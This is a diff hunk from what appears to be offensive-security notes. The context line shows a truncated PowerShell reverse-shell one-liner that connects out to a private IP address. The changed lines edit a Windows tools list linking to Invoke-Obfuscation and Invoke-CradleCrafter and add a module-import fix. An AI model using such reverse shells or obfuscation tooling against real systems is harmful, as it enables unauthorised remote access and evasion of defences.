@@ -7,4 +7,8 @@ powershell -nop -c "$client = New-Object System.Net.Sockets.TCPClient('192.168.0
 ===TOOLS===
 WINDOWS:
 https://github.com/danielbohannon/Invoke-obfuscation
-https://github.com/danielbohannon/Invoke-CradleCrafter/blob/master/Invoke-CradleCrafter.psd1
+
+https://github.com/danielbohannon/Invoke-CradleCrafter/blob/master/Invoke-CradleCrafter
+(NOTE: fix the import-module issue with this:
+https://stackoverflow.com/questions/6412921/powershell-import-module-doesnt-find-modules)
+
